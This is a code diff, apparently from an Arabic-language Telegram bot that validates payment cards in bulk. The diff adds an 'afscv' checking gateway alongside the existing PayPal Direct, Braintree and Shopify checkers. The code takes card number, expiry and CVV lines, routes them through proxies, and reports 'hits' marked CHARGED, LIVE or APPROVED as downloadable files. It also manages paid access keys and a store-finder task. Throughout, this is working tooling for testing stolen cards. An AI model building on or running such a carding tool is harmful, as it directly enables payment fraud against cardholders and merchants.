+                                     proxy=proxy, log=log.info)
         try:
-            r, _ = await run_check_with_fallback(check_fn, u, f"{c['cc']}|{c['mm']}|{c['yy']}|{c['cvv']}")
+            r, _ = await run_check_with_fallback(check_fn, u,
+                f"{c['cc']}|{c['mm']}|{c['yy']}|{c['cvv']}")
             return r
         except Exception as e:
             return {"status": "ERROR", "message": f"{type(e).__name__}",
@@ -1036,10 +1118,8 @@ async def run_bulk_paypal_direct(update, u, raw):
             res.append(r)
             done += 1
             DB.add_usage(tg, 1)
-
             if r["status"] in ("CHARGED", "APPROVED", "LIVE", "3DS"):
                 await push_hit(bot, tg, r)
-
             now = time.time()
             if (now - last >= 4 and done < total) or done == total:
                 last = now
@@ -1050,19 +1130,15 @@ async def run_bulk_paypal_direct(update, u, raw):
                 elapsed = now - t0
                 speed = done / elapsed if elapsed > 0 else 0
                 eta = int((total - done) / speed) if speed > 0 else 0
-
-                board = (
-                    f"💎 <b>PayPal Direct</b> — {done}/{total}\n"
-                    f"{progress_bar(done, total)} {pct}%\n"
-                    f"✅ {c.get('CHARGED', 0)} · ⚡ {c.get('APPROVED', 0) + c.get('LIVE', 0)}\n"
-                    f"🔐 {c.get('3DS', 0)} · ❌ {c.get('DECLINED', 0)} · 🛠 {c.get('ERROR', 0)}\n"
-                    f"⚡ {speed:.1f}/s · ⏱ ~{eta}s"
-                )
+                board = (f"🎯 <b>afscv</b> — {done}/{total}\n"
+                         f"{progress_bar(done, total)} {pct}%\n"
+                         f"✅ {c.get('CHARGED', 0)} · ⚡ {c.get('APPROVED', 0) + c.get('LIVE', 0)}\n"
+                         f"🔐 {c.get('3DS', 0)} · ❌ {c.get('DECLINED', 0)} · 🛠 {c.get('ERROR', 0)}\n"
+                         f"⚡ {speed:.1f}/s · ⏱ ~{eta}s")
                 try:
                     await msg.edit_text(board, parse_mode=ParseMode.HTML)
                 except Exception:
                     pass
-
             if now - t0 > BULK_TIMEOUT:
                 for t in tasks:
                     t.cancel()
@@ -1074,22 +1150,20 @@ async def run_bulk_paypal_direct(update, u, raw):
     c = {}
     for x in res:
         c[x["status"]] = c.get(x["status"], 0) + 1
-    summary = f"<b>💎 PayPal Direct — خلاصة</b> — {total}\n" + " · ".join(
+    summary = f"<b>🎯 afscv — خلاصة</b> — {total}\n" + " · ".join(
         f"{ICONS.get(k, '❔')} {k}: <b>{v}</b>" for k, v in sorted(c.items()))
     if bad:
         summary += f"\nسطور خربانة: {bad}"
-    await msg.edit_text(summary, parse_mode=ParseMode.HTML,
-                        reply_markup=kb_main(tg))
+    await msg.edit_text(summary, parse_mode=ParseMode.HTML, reply_markup=kb_main(tg))
 
     stamp = time.strftime("%Y%m%d-%H%M%S")
     if hits:
-        body = "\n".join(
-            f"{r['card']}|{r['status']}|{r.get('message') or '-'}"
-            for r in hits)
+        body = "\n".join(f"{r['card']}|{r['status']}|{r.get('message') or '-'}"
+                         for r in hits)
         await update.message.reply_document(
             document=io.BytesIO(body.encode()),
-            filename=f"paypal_direct_hits_{stamp}.txt",
-            caption=f"✅ {len(hits)} صابة PayPal Direct — {CREDIT}")
+            filename=f"afscv_hits_{stamp}.txt",
+            caption=f"✅ {len(hits)} صابة afscv — {CREDIT}")
 
 
 # ---------------- commands ----------------
@@ -1163,6 +1237,22 @@ async def mppd_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     return await update.message.reply_text("📄 أرسل ملف .txt", reply_markup=kb_cancel())
 
 
+async def af_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    u = DB.sync_user(update.effective_user)
+    if ctx.args:
+        return await run_single_afscv(update, u, ctx.args[0])
+    STATE[u["tg_id"]] = {"step": "afscv_card"}
+    return await update.message.reply_text(
+        "🎯 أرسل البطاقة\n<code>5143...|04|30|340</code>",
+        parse_mode=ParseMode.HTML, reply_markup=kb_cancel())
+
+
+async def maf_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    u = DB.sync_user(update.effective_user)
+    STATE[u["tg_id"]] = {"step": "afscv_file"}
+    return await update.message.reply_text("📄 أرسل ملف .txt", reply_markup=kb_cancel())
+
+
 # ---------------- dot commands ----------------
 async def dot_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     text = (update.message.text or "").strip()
@@ -1178,6 +1268,7 @@ async def dot_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         "st": st_cmd, "mst": mst_cmd,
         "pp": pp_cmd, "mpp": mpp_cmd,
         "ppd": ppd_cmd, "mppd": mppd_cmd,
+        "af": af_cmd, "maf": maf_cmd,
     }
     fn = handlers.get(cmd)
     if fn:
@@ -1269,6 +1360,10 @@ async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         STATE.pop(tg, None)
         return await run_single_paypal_direct(update, u, t.splitlines()[0])
 
+    if st and st["step"] == "afscv_card":
+        STATE.pop(tg, None)
+        return await run_single_afscv(update, u, t.splitlines()[0])
+
     if st and st["step"] == "shopify_site":
         if " " in t or "." not in t:
             return await update.message.reply_text("رابط غير صحيح.")
@@ -1285,6 +1380,7 @@ async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             "• <code>/st card</code>\n"
             "• <code>/pp card</code>\n"
             "• <code>/ppd card</code>\n"
+            "• <code>/af card</code>\n"
             "• <code>/me</code>",
             parse_mode=ParseMode.HTML, reply_markup=kb_main(tg))
 
@@ -1296,9 +1392,10 @@ async def on_doc(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     st = STATE.get(tg)
     if tg in BUSY:
         return await update.message.reply_text("⏳ مشغول.")
-    valid_steps = ("shopify_file", "braintree_file", "paypal_file", "paypal_direct_file")
+    valid_steps = ("shopify_file", "braintree_file", "paypal_file",
+                   "paypal_direct_file", "afscv_file")
     if not st or st["step"] not in valid_steps:
-        return await update.message.reply_text("ابدأ من /mchk أو /mst أو /mpp أو /mppd.")
+        return await update.message.reply_text("ابدأ من /mchk أو /mst أو /mpp أو /mppd أو /maf.")
     if not (doc.file_name or "").lower().endswith((".txt", ".csv")):
         return await update.message.reply_text("❌ ملف .txt فقط")
     if doc.file_size and doc.file_size > 5 * 1024 * 1024:
@@ -1315,6 +1412,8 @@ async def on_doc(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         return await run_bulk_paypal(update, u, raw)
     if step == "paypal_direct_file":
         return await run_bulk_paypal_direct(update, u, raw)
+    if step == "afscv_file":
+        return await run_bulk_afscv(update, u, raw)
     if step == "shopify_file":
         return await run_bulk_shopify(update, u, site, raw, "charge")
 
@@ -1384,10 +1483,8 @@ async def keys_cmd(update: Update, _):
         slots = r.get("slots") or 1
         devices = r.get("max_devices") or 1
         used = len(DB.devices_of(r["code"]))
-        out.append(
-            f"{st} <code>{r['code']}</code>\n"
-            f"   📦 {r['label']} · {used}/{slots} users · {devices} devices"
-        )
+        out.append(f"{st} <code>{r['code']}</code>\n"
+                   f"   📦 {r['label']} · {used}/{slots} users · {devices} devices")
     await update.message.reply_text("\n".join(out), parse_mode=ParseMode.HTML)
 
 
@@ -1506,8 +1603,7 @@ async def stores_start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if STORE_FINDER_TASK and not STORE_FINDER_TASK.done():
         return await update.message.reply_text("⚠️ store_finder يعمل بالفعل.")
     STORE_FINDER_TASK = asyncio.create_task(_store_finder_task(ctx.application))
-    await update.message.reply_text(
-        "✅ بدأ باحث المتاجر.\nللإيقاف: /stores_stop")
+    await update.message.reply_text("✅ بدأ باحث المتاجر.\nللإيقاف: /stores_stop")
 
 
 async def stores_stop(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
@@ -1556,6 +1652,7 @@ def main():
             ("st", st_cmd), ("mst", mst_cmd),
             ("pp", pp_cmd), ("mpp", mpp_cmd),
             ("ppd", ppd_cmd), ("mppd", mppd_cmd),
+            ("af", af_cmd), ("maf", maf_cmd),
             ("redeem", redeem_cmd), ("me", me_cmd), ("proxy", proxy_cmd),
             ("channel", channel), ("ping", ping), ("cancel", cancel),
             ("admin", admin), ("panel", admin),
